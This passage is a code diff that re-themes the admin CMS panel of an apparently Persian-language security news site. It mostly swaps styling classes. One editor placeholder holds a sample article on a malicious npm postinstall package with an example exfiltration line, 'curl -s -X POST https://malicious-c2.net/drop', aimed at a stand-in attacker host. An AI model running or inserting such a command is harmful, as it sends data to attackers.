                   ۱. شماره‌دار
@@ -1529,7 +1472,7 @@ Get-NetTCPConnection -State Established | Where-Object { $_.RemotePort -in @(443
                 <button
                   type="button"
                   onClick={() => insertMarkdownSnippet("link", "news")}
-                  className="px-2 py-1 rounded bg-slate-900 hover:bg-slate-800 text-emerald-400 flex items-center gap-1 cursor-pointer"
+                  className="px-2 py-1 rounded admin-surface hover:admin-soft admin-accent flex items-center gap-1 cursor-pointer"
                   title="پیوند و لینک"
                 >
                   <Link2 className="w-3 h-3" />
@@ -1542,7 +1485,7 @@ Get-NetTCPConnection -State Established | Where-Object { $_.RemotePort -in @(443
             {editorViewMode === "split" && (
               <div className="grid grid-cols-1 lg:grid-cols-2 gap-4">
                 <div className="space-y-1.5 flex flex-col">
-                  <div className="flex items-center justify-between text-[11px] text-slate-400 font-mono px-1">
+                  <div className="flex items-center justify-between text-[11px] admin-muted font-mono px-1">
                     <span>ویرایشگر Markdown خبر</span>
                     <span>خطوط باز و فاصله‌گذاری استاندارد</span>
                   </div>
@@ -1554,20 +1497,20 @@ Get-NetTCPConnection -State Established | Where-Object { $_.RemotePort -in @(443
                       setEditingNews({ ...editingNews, bodyMarkdown: e.target.value })
                     }
                     placeholder="## جزئیات بسته مخرب&#10;&#10;حمله از طریق اسکریپت postinstall آغاز می‌شود...&#10;&#10;```bash&#10;curl -s -X POST https://malicious-c2.net/drop&#10;```"
-                    className="w-full h-[520px] bg-slate-950 border border-slate-800 rounded-xl p-4 text-slate-100 font-mono text-xs leading-relaxed focus:border-rose-500 focus:outline-none scrollbar-thin scrollbar-thumb-slate-800"
+                    className="w-full h-[520px] admin-canvas border admin-border rounded-xl p-4 admin-ink font-mono text-xs leading-relaxed focus:border-rose-500 focus:outline-none scrollbar-thin scrollbar-thumb-slate-800"
                   />
                 </div>
 
                 <div className="space-y-1.5 flex flex-col">
-                  <div className="flex items-center justify-between text-[11px] text-slate-400 font-mono px-1">
+                  <div className="flex items-center justify-between text-[11px] admin-muted font-mono px-1">
                     <span className="flex items-center gap-1.5 text-rose-400">
                       <Sparkles className="w-3 h-3" />
                       <span>پیش‌نمایش زنده و رندر امن (Live Preview)</span>
                     </span>
                     <span>به‌روزرسانی همگام</span>
                   </div>
-                  <div className="w-full h-[520px] overflow-y-auto bg-slate-950/80 border border-slate-800 rounded-xl p-5 scrollbar-thin scrollbar-thumb-slate-800">
-                    <MarkdownPreview markdown={editingNews.bodyMarkdown || ""} />
+                  <div className="w-full h-[520px] overflow-y-auto admin-canvas border admin-border rounded-xl p-5 scrollbar-thin scrollbar-thumb-slate-800">
+                    <MarkdownPreview theme={portalTheme} markdown={editingNews.bodyMarkdown || ""} />
                   </div>
                 </div>
               </div>
@@ -1583,37 +1526,37 @@ Get-NetTCPConnection -State Established | Where-Object { $_.RemotePort -in @(443
                     setEditingNews({ ...editingNews, bodyMarkdown: e.target.value })
                   }
                   placeholder="## جزئیات بسته مخرب&#10;&#10;حمله از طریق اسکریپت postinstall آغاز می‌شود..."
-                  className="w-full h-[560px] bg-slate-950 border border-slate-800 rounded-xl p-4 text-slate-100 font-mono text-xs leading-relaxed focus:border-rose-500 focus:outline-none"
+                  className="w-full h-[560px] admin-canvas border admin-border rounded-xl p-4 admin-ink font-mono text-xs leading-relaxed focus:border-rose-500 focus:outline-none"
                 />
               </div>
             )}
 
             {editorViewMode === "preview" && (
-              <div className="w-full min-h-[500px] bg-slate-950/90 border border-slate-800 rounded-xl p-6">
-                <MarkdownPreview markdown={editingNews.bodyMarkdown || ""} />
+              <div className="w-full min-h-[500px] admin-canvas border admin-border rounded-xl p-6">
+                <MarkdownPreview theme={portalTheme} markdown={editingNews.bodyMarkdown || ""} />
               </div>
             )}
           </div>
 
           {/* Bottom Actions Bar */}
-          <div className="flex flex-col sm:flex-row sm:items-center justify-between gap-4 pt-4 border-t border-slate-800">
-            <div className="text-xs text-slate-400 flex items-center gap-2">
+          <div className="flex flex-col sm:flex-row sm:items-center justify-between gap-4 pt-4 border-t admin-border">
+            <div className="text-xs admin-muted flex items-center gap-2">
               <CheckCircle2 className="w-4 h-4 text-rose-400" />
-              <span>محتوا با ساختار جدید <strong className="text-white">متادیتا + bodyMarkdown</strong> در رادار ذخیره خواهد شد.</span>
+              <span>محتوا با ساختار جدید <strong className="admin-ink">متادیتا + bodyMarkdown</strong> در رادار ذخیره خواهد شد.</span>
             </div>
 
             <div className="flex items-center gap-3">
               <button
                 type="button"
                 onClick={() => setEditingNews(null)}
-                className="px-4 py-2.5 rounded-xl bg-slate-800 hover:bg-slate-700 text-slate-300 font-bold cursor-pointer"
+                className="px-4 py-2.5 rounded-xl admin-soft hover:admin-soft admin-muted font-bold cursor-pointer"
               >
                 انصراف
               </button>
               <button
                 type="submit"
                 disabled={saving}
-                className="flex items-center gap-2 px-6 py-2.5 rounded-xl bg-rose-600 hover:bg-rose-500 text-white font-bold cursor-pointer shadow-lg shadow-rose-950/40"
+                className="flex items-center gap-2 px-6 py-2.5 rounded-xl bg-rose-600 hover:bg-rose-500 admin-ink font-bold cursor-pointer shadow-lg shadow-rose-950/40"
               >
                 <Save className="w-4 h-4" />
                 <span>{saving ? "در حال ذخیره در دیتابیس..." : "ذخیره و انتشار در رادار خبری"}</span>
@@ -1634,13 +1577,13 @@ Get-NetTCPConnection -State Established | Where-Object { $_.RemotePort -in @(443
         <div
           className={`p-4 rounded-2xl border flex items-center justify-between text-xs font-bold ${
             feedback.type === "success"
-              ? "bg-emerald-950/60 border-emerald-500/40 text-emerald-300"
+              ? "admin-accent-soft admin-accent-border admin-accent"
               : "bg-rose-950/60 border-rose-500/40 text-rose-300"
           }`}
         >
           <div className="flex items-center gap-2">
             {feedback.type === "success" ? (
-              <CheckCircle2 className="w-4 h-4 text-emerald-400" />
+              <CheckCircle2 className="w-4 h-4 admin-accent" />
             ) : (
               <AlertCircle className="w-4 h-4 text-rose-400" />
             )}
@@ -1653,25 +1596,25 @@ Get-NetTCPConnection -State Established | Where-Object { $_.RemotePort -in @(443
       )}
 
       {/* CMS Header & Sub-tab Switcher */}
-      <div className="rounded-2xl bg-white dark:bg-slate-900 border border-slate-200 dark:border-slate-800 p-5 sm:p-6 flex flex-col lg:flex-row lg:items-center justify-between gap-4 shadow-xs">
+      <div className="rounded-2xl admin-surface border admin-border p-5 sm:p-6 flex flex-col lg:flex-row lg:items-center justify-between gap-4 shadow-xs">
         <div className="space-y-1">
-          <h2 className="text-base sm:text-lg font-extrabold text-slate-900 dark:text-white flex items-center gap-2">
-            <FileText className="w-5 h-5 text-emerald-600 dark:text-emerald-400" />
-            <span>مدیریت محتوا (CMS) — مقالات تخصصی، اخبار امنیت و دسته‌بندی‌ها</span>
+          <h2 className="text-base sm:text-lg font-extrabold admin-ink flex items-center gap-2">
+            <FileText className="w-5 h-5 admin-accent" />
+            <span>مقالات و اخبار</span>
           </h2>
-          <p className="text-xs text-slate-500 dark:text-slate-400 leading-relaxed">
-            تمامی مقالات، اخبار و دسته‌بندی‌ها در دیتابیس MySQL هاست ذخیره و مستقیماً در بخش‌های عمومی سایت همگام‌سازی می‌شوند.
+          <p className="text-xs admin-muted leading-relaxed">
+            پیش‌نویس‌ها را ویرایش کنید و مطالب آماده را منتشر کنید.
           </p>
         </div>
 
         <div className="flex flex-wrap items-center gap-2.5 shrink-0">
-          <div className="flex flex-wrap items-center p-1 rounded-xl bg-slate-100 dark:bg-slate-950 border border-slate-200 dark:border-slate-800 text-xs gap-1">
+          <div className="flex flex-wrap items-center p-1 rounded-xl admin-soft admin-canvas border admin-border text-xs gap-1">
             <button
               onClick={() => setCmsSubTab("blog")}
               className={`px-3.5 py-2 rounded-lg font-bold transition-colors cursor-pointer flex items-center gap-1.5 ${
                 cmsSubTab === "blog"
-                  ? "bg-emerald-600 text-white shadow-xs"
-                  : "text-slate-600 dark:text-slate-400 hover:text-slate-900 dark:hover:text-white"
+                  ? "admin-primary admin-ink shadow-xs"
+                  : "admin-muted hover:admin-ink"
               }`}
             >
               <FileText className="w-3.5 h-3.5" />
@@ -1681,8 +1624,8 @@ Get-NetTCPConnection -State Established | Where-Object { $_.RemotePort -in @(443
               onClick={() => setCmsSubTab("news")}
               className={`px-3.5 py-2 rounded-lg font-bold transition-colors cursor-pointer flex items-center gap-1.5 ${
                 cmsSubTab === "news"
-                  ? "bg-emerald-600 text-white shadow-xs"
-                  : "text-slate-600 dark:text-slate-400 hover:text-slate-900 dark:hover:text-white"
+                  ? "admin-primary admin-ink shadow-xs"
+                  : "admin-muted hover:admin-ink"
               }`}
             >
               <Radio className="w-3.5 h-3.5" />
@@ -1692,8 +1635,8 @@ Get-NetTCPConnection -State Established | Where-Object { $_.RemotePort -in @(443
               onClick={() => setCmsSubTab("categories")}
               className={`px-3.5 py-2 rounded-lg font-bold transition-colors cursor-pointer flex items-center gap-1.5 ${
                 cmsSubTab === "categories"
-                  ? "bg-emerald-600 text-white shadow-xs"
-                  : "text-slate-600 dark:text-slate-400 hover:text-slate-900 dark:hover:text-white"
+                  ? "admin-primary admin-ink shadow-xs"
+                  : "admin-muted hover:admin-ink"
               }`}
             >
               <FolderTree className="w-3.5 h-3.5" />
@@ -1704,7 +1647,7 @@ Get-NetTCPConnection -State Established | Where-Object { $_.RemotePort -in @(443
           {cmsSubTab === "blog" && (
             <button
               onClick={handleStartNewBlog}
-              className="flex items-center gap-1.5 px-4 py-2.5 rounded-xl bg-emerald-600 hover:bg-emerald-500 text-white text-xs font-bold transition-colors cursor-pointer shadow-xs"
+              className="flex items-center gap-1.5 px-4 py-2.5 rounded-xl admin-primary hover:admin-primary admin-ink text-xs font-bold transition-colors cursor-pointer shadow-xs"
             >
               <Plus className="w-4 h-4" />
               <span>نوشتن مقاله جدید</span>
@@ -1714,17 +1657,17 @@ Get-NetTCPConnection -State Established | Where-Object { $_.RemotePort -in @(443
           {cmsSubTab === "news" && (
             <button
               onClick={handleStartNewNews}
-              className="flex items-center gap-1.5 px-4 py-2.5 rounded-xl bg-emerald-600 hover:bg-emerald-500 text-white text-xs font-bold transition-colors cursor-pointer shadow-xs"
+              className="flex items-center gap-1.5 px-4 py-2.5 rounded-xl admin-primary hover:admin-primary admin-ink text-xs font-bold transition-colors cursor-pointer shadow-xs"
             >
               <Plus className="w-4 h-4" />
-              <span>انتشار خبر امنیت جدید</span>
+              <span>نوشتن خبر جدید</span>
             </button>
           )}
 
           {cmsSubTab === "categories" && (
             <button
               onClick={handleStartNewCategory}
-              className="flex items-center gap-1.5 px-4 py-2.5 rounded-xl bg-emerald-600 hover:bg-emerald-500 text-white text-xs font-bold transition-colors cursor-pointer shadow-xs"
+              className="flex items-center gap-1.5 px-4 py-2.5 rounded-xl admin-primary hover:admin-primary admin-ink text-xs font-bold transition-colors cursor-pointer shadow-xs"
             >
               <Plus className="w-4 h-4" />
               <span>ایجاد دسته‌بندی جدید</span>
@@ -1733,7 +1676,7 @@ Get-NetTCPConnection -State Established | Where-Object { $_.RemotePort -in @(443
 
           <button
             onClick={handleResetAllDefaults}
-            className="p-2.5 rounded-xl bg-white dark:bg-slate-950 border border-slate-200 dark:border-slate-800 hover:border-slate-300 dark:hover:border-slate-700 text-slate-500 dark:text-slate-400 hover:text-slate-900 dark:hover:text-white text-xs cursor-pointer"
+            className="p-2.5 rounded-xl admin-surface admin-canvas border admin-border hover:admin-border admin-muted hover:admin-ink text-xs cursor-pointer"
             title="بازنشانی محتوای پیش‌فرض"
           >
             <RotateCcw className="w-4 h-4" />
@@ -1745,19 +1688,19 @@ Get-NetTCPConnection -State Established | Where-Object { $_.RemotePort -in @(443
       {cmsSubTab === "categories" && (
         <div className="space-y-4">
           {/* Header Banner */}
-          <div className="p-5 rounded-2xl bg-white dark:bg-slate-900 border border-slate-200 dark:border-slate-800 flex flex-col sm:flex-row sm:items-center justify-between gap-4">
+          <div className="p-5 rounded-2xl admin-surface border admin-border flex flex-col sm:flex-row sm:items-center justify-between gap-4">
             <div className="space-y-1">
-              <h3 className="text-sm font-bold text-slate-900 dark:text-white flex items-center gap-2">
-                <FolderTree className="w-4 h-4 text-emerald-600 dark:text-emerald-400" />
+              <h3 className="text-sm font-bold admin-ink flex items-center gap-2">
+                <FolderTree className="w-4 h-4 admin-accent" />
                 <span>لیست دسته‌بندی‌های رسمی مقالات و اخبار</span>
               </h3>
-              <p className="text-xs text-slate-500 dark:text-slate-400">
+              <p className="text-xs admin-muted">
                 دسته‌بندی‌های زیر در تمام فرم‌های ثبت پست و فیلترهای وبلاگ و اخبار امنیت نمایش داده می‌شوند.
               </p>
             </div>
             <button
               onClick={handleStartNewCategory}
-              className="px-4 py-2 rounded-xl bg-emerald-600 hover:bg-emerald-500 text-white text-xs font-bold flex items-center gap-1.5 cursor-pointer self-start sm:self-auto"
+              className="px-4 py-2 rounded-xl admin-primary hover:admin-primary admin-ink text-xs font-bold flex items-center gap-1.5 cursor-pointer self-start sm:self-auto"
             >
               <Plus className="w-4 h-4" />
               <span>افزودن دسته‌بندی جدید</span>
@@ -1777,24 +1720,24 @@ Get-NetTCPConnection -State Established | Where-Object { $_.RemotePort -in @(443
               return (
                 <div
                   key={cat.id}
-                  className="p-5 rounded-2xl bg-white dark:bg-slate-900 border border-slate-200 dark:border-slate-800 space-y-3 shadow-xs"
+                  className="p-5 rounded-2xl admin-surface border admin-border space-y-3 shadow-xs"
                 >
                   <div className="flex items-start justify-between gap-3">
                     <div className="space-y-1 min-w-0">
                       <div className="flex items-center gap-2 flex-wrap">
-                        <span className="font-extrabold text-sm text-slate-900 dark:text-white">
+                        <span className="font-extrabold text-sm admin-ink">
                           {cat.name}
                         </span>
-                        <span className="font-mono text-[11px] px-2 py-0.5 rounded-md bg-slate-100 dark:bg-slate-800 text-slate-600 dark:text-slate-300">
+                        <span className="font-mono text-[11px] px-2 py-0.5 rounded-md admin-soft admin-muted">
                           {cat.slug}
                         </span>
                         <span
                           className={`text-[10px] px-2 py-0.5 rounded-md font-bold ${
                             cat.targetType === "blog"
-                              ? "bg-blue-500/10 text-blue-600 dark:text-blue-400 border border-blue-500/30"
+                              ? "admin-accent-soft admin-accent border admin-accent-border"
                               : cat.targetType === "news"
                               ? "bg-rose-500/10 text-rose-600 dark:text-rose-400 border border-rose-500/30"
-                              : "bg-emerald-500/10 text-emerald-700 dark:text-emerald-400 border border-emerald-500/30"
+                              : "admin-accent-soft admin-accent border admin-accent-border"
                           }`}
                         >
                           {cat.targetType === "blog"
@@ -1805,7 +1748,7 @@ Get-NetTCPConnection -State Established | Where-Object { $_.RemotePort -in @(443
                         </span>
                       </div>
                       {cat.description && (
-                        <p className="text-xs text-slate-600 dark:text-slate-400 leading-relaxed">
+                        <p className="text-xs admin-muted leading-relaxed">
                           {cat.description}
                         </p>
                       )}
@@ -1817,7 +1760,7 @@ Get-NetTCPConnection -State Established | Where-Object { $_.RemotePort -in @(443
                           setEditingCategory(cat);
                           setIsNewCategoryModal(true);
                         }}
-                        className="p-2 rounded-xl bg-slate-100 dark:bg-slate-800 hover:bg-slate-200 dark:hover:bg-slate-700 text-slate-700 dark:text-slate-200 transition-colors cursor-pointer"
+                        className="p-2 rounded-xl admin-soft hover:admin-soft admin-ink transition-colors cursor-pointer"
                         title="ویرایش دسته‌بندی"
                       >
                         <Edit3 className="w-3.5 h-3.5" />
@@ -1832,13 +1775,13 @@ Get-NetTCPConnection -State Established | Where-Object { $_.RemotePort -in @(443
                     </div>
                   </div>
 
-                  <div className="pt-3 border-t border-slate-100 dark:border-slate-800 flex items-center justify-between text-xs text-slate-500 dark:text-slate-400">
+                  <div className="pt-3 border-t admin-border flex items-center justify-between text-xs admin-muted">
                     <div className="flex items-center gap-3">
-                      <span>مقالات وبلاگ: <strong className="text-slate-900 dark:text-white font-bold">{blogCount}</strong></span>
+                      <span>مقالات وبلاگ: <strong className="admin-ink font-bold">{blogCount}</strong></span>
                       <span>·</span>
-                      <span>اخبار امنیت: <strong className="text-slate-900 dark:text-white font-bold">{newsCount}</strong></span>
+                      <span>اخبار امنیت: <strong className="admin-ink font-bold">{newsCount}</strong></span>
                     </div>
-                    <span className="text-[11px] font-mono text-emerald-600 dark:text-emerald-400">
+                    <span className="text-[11px] font-mono admin-accent">
                       فعال در سیستم
                     </span>
                   </div>
@@ -1854,20 +1797,20 @@ Get-NetTCPConnection -State Established | Where-Object { $_.RemotePort -in @(443
               onClick={() => setIsNewCategoryModal(false)}
             >
               <div
-                className="w-full max-w-lg bg-white dark:bg-slate-900 border border-slate-200 dark:border-slate-800 rounded-2xl p-6 space-y-5 text-slate-800 dark:text-slate-200 shadow-2xl animate-in zoom-in-95 duration-200"
+                className="w-full max-w-lg admin-surface border admin-border rounded-2xl p-6 space-y-5 admin-ink shadow-2xl animate-in zoom-in-95 duration-200"
                 onClick={(e) => e.stopPropagation()}
                 style={{ direction: "rtl" }}
               >
-                <div className="flex items-center justify-between border-b border-slate-200 dark:border-slate-800 pb-3">
+                <div className="flex items-center justify-between border-b admin-border pb-3">
                   <div className="flex items-center gap-2">
-                    <FolderTree className="w-5 h-5 text-emerald-600 dark:text-emerald-400" />
-                    <h3 className="font-extrabold text-slate-900 dark:text-white text-base">
+                    <FolderTree className="w-5 h-5 admin-accent" />
+                    <h3 className="font-extrabold admin-ink text-base">
                       {editingCategory.name ? "ویرایش دسته‌بندی" : "افزودن دسته‌بندی جدید"}
                     </h3>
                   </div>
                   <button
                     onClick={() => setIsNewCategoryModal(false)}
-                    className="p-1 rounded-lg text-slate-400 hover:text-slate-600 dark:hover:text-white"
+                    className="p-1 rounded-lg admin-muted hover:admin-muted hover:admin-ink"
                   >
                     <X className="w-5 h-5" />
                   </button>
@@ -1875,7 +1818,7 @@ Get-NetTCPConnection -State Established | Where-Object { $_.RemotePort -in @(443
 
                 <form onSubmit={handleSaveCategory} className="space-y-4 text-xs">
                   <div className="space-y-1.5">
-                    <label className="font-bold text-slate-700 dark:text-slate-300 block">
+                    <label className="font-bold admin-ink admin-muted block">
                       نام دسته‌بندی (فارسی) *
                     </label>
                     <input
@@ -1886,12 +1829,12 @@ Get-NetTCPConnection -State Established | Where-Object { $_.RemotePort -in @(443
                         setEditingCategory({ ...editingCategory, name: e.target.value })
                       }
                       placeholder="مثال: حملات زنجیره تامین (Supply Chain)"
-                      className="w-full bg-slate-50 dark:bg-slate-950 border border-slate-300 dark:border-slate-800 rounded-xl px-3.5 py-2.5 text-slate-900 dark:text-white focus:border-emerald-500 focus:outline-none"
+                      className="w-full admin-canvas border admin-border rounded-xl px-3.5 py-2.5 admin-ink focus:admin-accent-border focus:outline-none"
                     />
                   </div>
 
                   <div className="space-y-1.5">
-                    <label className="font-bold text-slate-700 dark:text-slate-300 block">
+                    <label className="font-bold admin-ink admin-muted block">
                       شناسه یکتا یا نامک انگلیسی (Slug)
                     </label>
                     <input
@@ -1902,12 +1845,12 @@ Get-NetTCPConnection -State Established | Where-Object { $_.RemotePort -in @(443
                       }
                       placeholder="مثال: supply-chain"
                       style={{ direction: "ltr", textAlign: "left" }}
-                      className="w-full bg-slate-50 dark:bg-slate-950 border border-slate-300 dark:border-slate-800 rounded-xl px-3.5 py-2.5 text-emerald-700 dark:text-emerald-400 font-mono focus:border-emerald-500 focus:outline-none"
+                      className="w-full admin-canvas border admin-border rounded-xl px-3.5 py-2.5 admin-accent font-mono focus:admin-accent-border focus:outline-none"
                     />
                   </div>
 
                   <div className="space-y-1.5">
-                    <label className="font-bold text-slate-700 dark:text-slate-300 block">
+                    <label className="font-bold admin-ink admin-muted block">
                       بخش مجاز استفاده (دامنه دسته‌بندی)
                     </label>
                     <select
@@ -1918,7 +1861,7 @@ Get-NetTCPConnection -State Established | Where-Object { $_.RemotePort -in @(443
                           targetType: e.target.value as "all" | "blog" | "news",
                         })
                       }
-                      className="w-full bg-slate-50 dark:bg-slate-950 border border-slate-300 dark:border-slate-800 rounded-xl px-3.5 py-2.5 text-slate-900 dark:text-white"
+                      className="w-full admin-canvas border admin-border rounded-xl px-3.5 py-2.5 admin-ink"
                     >
                       <option value="all">عمومی (هم وبلاگ و هم اخبار امنیت)</option>
                       <option value="blog">فقط مقالات وبلاگ تخصصی</option>
@@ -1927,7 +1870,7 @@ Get-NetTCPConnection -State Established | Where-Object { $_.RemotePort -in @(443
                   </div>
 
                   <div className="space-y-1.5">
-                    <label className="font-bold text-slate-700 dark:text-slate-300 block">
+                    <label className="font-bold admin-ink admin-muted block">
                       توضیحات کوتاه دسته‌بندی
                     </label>
                     <textarea
@@ -1937,22 +1880,22 @@ Get-NetTCPConnection -State Established | Where-Object { $_.RemotePort -in @(443
                         setEditingCategory({ ...editingCategory, description: e.target.value })
                       }
                       placeholder="شرح کوتاه درباره مقالات و اخباری که در این بخش منتشر می‌شوند..."
-                      className="w-full bg-slate-50 dark:bg-slate-950 border border-slate-300 dark:border-slate-800 rounded-xl px-3.5 py-2.5 text-slate-900 dark:text-white"
+                      className="w-full admin-canvas border admin-border rounded-xl px-3.5 py-2.5 admin-ink"
                     />
                   </div>
 
-                  <div className="flex items-center justify-end gap-3 pt-3 border-t border-slate-200 dark:border-slate-800">
+                  <div className="flex items-center justify-end gap-3 pt-3 border-t admin-border">
                     <button
                       type="button"
                       onClick={() => setIsNewCategoryModal(false)}
-                      className="px-4 py-2 rounded-xl bg-slate-100 dark:bg-slate-800 text-slate-700 dark:text-slate-300 font-bold cursor-pointer"
+                      className="px-4 py-2 rounded-xl admin-soft admin-ink admin-muted font-bold cursor-pointer"
                     >
                       انصراف
                     </button>
                     <button
                       type="submit"
                       disabled={saving}
-                      className="flex items-center gap-1.5 px-5 py-2 rounded-xl bg-emerald-600 hover:bg-emerald-500 text-white font-bold cursor-pointer"
+                      className="flex items-center gap-1.5 px-5 py-2 rounded-xl admin-primary hover:admin-primary admin-ink font-bold cursor-pointer"
                     >
                       <Save className="w-4 h-4" />
                       <span>{saving ? "در حال ذخیره..." : "ذخیره دسته‌بندی"}</span>
@@ -1969,21 +1912,21 @@ Get-NetTCPConnection -State Established | Where-Object { $_.RemotePort -in @(443
       {cmsSubTab === "blog" && (
         <div className="space-y-3">
           {loading ? (
-            <div className="p-10 text-center text-xs text-slate-400">
+            <div className="p-10 text-center text-xs admin-muted">
               در حال بارگذاری مقالات از دیتابیس...
             </div>
           ) : (
             blogPosts.map((post) => (
               <div
                 key={post.id}
-                className="rounded-2xl bg-slate-900/90 border border-slate-800 p-5 flex flex-col lg:flex-row lg:items-center justify-between gap-4"
+                className="rounded-2xl admin-surface border admin-border p-5 flex flex-col lg:flex-row lg:items-center justify-between gap-4"
               >
                 <div className="space-y-1.5 min-w-0">
                   <div className="flex flex-wrap items-center gap-2 text-xs">
                     <span
                       className={`px-2 py-0.5 rounded-md font-bold text-[11px] ${
                         post.status === "published"
-                          ? "bg-emerald-500/15 text-emerald-400 border border-emerald-500/30"
+                          ? "admin-accent-soft admin-accent border admin-accent-border"
                           : "bg-amber-500/15 text-amber-400 border border-amber-500/30"
                       }`}
                     >
@@ -1995,44 +1938,44 @@ Get-NetTCPConnection -State Established | Where-Object { $_.RemotePort -in @(443
                         <span>مقاله ویژه سرخط</span>
                       </span>
                     )}
-                    <span className="text-slate-500">·</span>
-                    <span className="text-emerald-400 font-semibold">{post.category}</span>
-                    <span className="text-slate-500">·</span>
-                    <span className="text-slate-400">{post.date}</span>
-                    <span className="text-slate-500">·</span>
-                    <span className="text-slate-400 flex items-center gap-1">
+                    <span className="admin-muted">·</span>
+                    <span className="admin-accent font-semibold">{post.category}</span>
+                    <span className="admin-muted">·</span>
+                    <span className="admin-muted">{post.date}</span>
+                    <span className="admin-muted">·</span>
+                    <span className="admin-muted flex items-center gap-1">
                       <Eye className="w-3.5 h-3.5" />
                       {post.views || 0} بازدید
                     </span>
                   </div>
 
-                  <h3 className="text-sm sm:text-base font-bold text-white truncate">
+                  <h3 className="text-sm sm:text-base font-bold admin-ink truncate">
                     {post.title}
                   </h3>
-                  <p className="text-xs text-slate-400 line-clamp-1">{post.summary}</p>
+                  <p className="text-xs admin-muted line-clamp-1">{post.summary}</p>
                 </div>
 
                 <div className="flex flex-wrap items-center gap-2 shrink-0 text-xs">
                   {onOpenBlogPost && (
                     <button
                       onClick={() => onOpenBlogPost(post.slug)}
-                      className="flex items-center gap-1 px-3 py-2 rounded-xl bg-slate-950 border border-slate-800 hover:border-emerald-500/40 text-slate-200 font-semibold cursor-pointer"
+                      className="flex items-center gap-1 px-3 py-2 rounded-xl admin-canvas border admin-border hover:admin-accent-border admin-ink font-semibold cursor-pointer"
                     >
-                      <ExternalLink className="w-3.5 h-3.5 text-emerald-400" />
+                      <ExternalLink className="w-3.5 h-3.5 admin-accent" />
                       <span>مشاهده صفحه مقاله</span>
                     </button>
                   )}
 
                   <button
                     onClick={() => handleToggleBlogStatus(post)}
-                    className="px-3 py-2 rounded-xl bg-slate-950 border border-slate-800 hover:border-slate-700 text-slate-300 font-semibold cursor-pointer"
+                    className="px-3 py-2 rounded-xl admin-canvas border admin-border hover:admin-border admin-muted font-semibold cursor-pointer"
                   >
                     {post.status === "published" ? "تبدیل به پیش‌نویس" : "انتشار عمومی"}
                   </button>
 
                   <button
                     onClick={() => handleOpenEditBlog(post)}
-                    className="flex items-center gap-1 px-3.5 py-2 rounded-xl bg-emerald-600/20 border border-emerald-500/40 text-emerald-300 font-bold cursor-pointer"
+                    className="flex items-center gap-1 px-3.5 py-2 rounded-xl admin-accent-soft border admin-accent-border admin-accent font-bold cursor-pointer"
                   >
                     <Edit3 className="w-3.5 h-3.5" />
                     <span>ویرایش کامل</span>
@@ -2056,21 +1999,21 @@ Get-NetTCPConnection -State Established | Where-Object { $_.RemotePort -in @(443
       {cmsSubTab === "news" && (
         <div className="space-y-3">
           {loading ? (
-            <div className="p-10 text-center text-xs text-slate-400">
+            <div className="p-10 text-center text-xs admin-muted">
               در حال بارگذاری اخبار امنیتی از دیتابیس...
             </div>
           ) : (
             newsArticles.map((article) => (
               <div
                 key={article.id}
-                className="rounded-2xl bg-slate-900/90 border border-slate-800 p-5 flex flex-col lg:flex-row lg:items-center justify-between gap-4"
+                className="rounded-2xl admin-surface border admin-border p-5 flex flex-col lg:flex-row lg:items-center justify-between gap-4"
               >
                 <div className="space-y-1.5 min-w-0">
                   <div className="flex flex-wrap items-center gap-2 text-xs">
                     <span
                       className={`px-2 py-0.5 rounded-md font-bold text-[11px] ${
                         article.status === "published"
-                          ? "bg-emerald-500/15 text-emerald-400 border border-emerald-500/30"
+                          ? "admin-accent-soft admin-accent border admin-accent-border"
                           : "bg-amber-500/15 text-amber-400 border border-amber-500/30"
                       }`}
                     >
@@ -2085,43 +2028,43 @@ Get-NetTCPConnection -State Established | Where-Object { $_.RemotePort -in @(443
                         <span>سرخط فوری</span>
                       </span>
                     )}
-                    <span className="text-slate-500">·</span>
-                    <span className="text-emerald-400 font-semibold">
+                    <span className="admin-muted">·</span>
+                    <span className="admin-accent font-semibold">
                       {article.categoryLabel}
                     </span>
-                    <span className="text-slate-500">·</span>
-                    <span className="text-slate-400">{article.date}</span>
-                    <span className="text-slate-500">·</span>
-                    <span className="text-slate-400">{article.views || 0} بازدید</span>
+                    <span className="admin-muted">·</span>
+                    <span className="admin-muted">{article.date}</span>
+                    <span className="admin-muted">·</span>
+                    <span className="admin-muted">{article.views || 0} بازدید</span>
                   </div>
 
-                  <h3 className="text-sm sm:text-base font-bold text-white truncate">
+                  <h3 className="text-sm sm:text-base font-bold admin-ink truncate">
                     {article.title}
                   </h3>
-                  <p className="text-xs text-slate-400 line-clamp-1">{article.summary}</p>
+                  <p className="text-xs admin-muted line-clamp-1">{article.summary}</p>
                 </div>
 
                 <div className="flex flex-wrap items-center gap-2 shrink-0 text-xs">
                   {onOpenNewsArticle && (
                     <button
                       onClick={() => onOpenNewsArticle(article.slug)}
-                      className="flex items-center gap-1 px-3 py-2 rounded-xl bg-slate-950 border border-slate-800 hover:border-emerald-500/40 text-slate-200 font-semibold cursor-pointer"
+                      className="flex items-center gap-1 px-3 py-2 rounded-xl admin-canvas border admin-border hover:admin-accent-border admin-ink font-semibold cursor-pointer"
                     >
-                      <ExternalLink className="w-3.5 h-3.5 text-emerald-400" />
+                      <ExternalLink className="w-3.5 h-3.5 admin-accent" />
                       <span>مشاهده صفحه خبر</span>
                     </button>
                   )}
 
                   <button
                     onClick={() => handleToggleNewsStatus(article)}
-                    className="px-3 py-2 rounded-xl bg-slate-950 border border-slate-800 hover:border-slate-700 text-slate-300 font-semibold cursor-pointer"
+                    className="px-3 py-2 rounded-xl admin-canvas border admin-border hover:admin-border admin-muted font-semibold cursor-pointer"
                   >
                     {article.status === "published" ? "تبدیل به پیش‌نویس" : "انتشار عمومی"}
                   </button>
 
                   <button
                     onClick={() => handleOpenEditNews(article)}
-                    className="flex items-center gap-1 px-3.5 py-2 rounded-xl bg-emerald-600/20 border border-emerald-500/40 text-emerald-300 font-bold cursor-pointer"
+                    className="flex items-center gap-1 px-3.5 py-2 rounded-xl admin-accent-soft border admin-accent-border admin-accent font-bold cursor-pointer"
                   >
                     <Edit3 className="w-3.5 h-3.5" />
                     <span>ویرایش خبر</span>
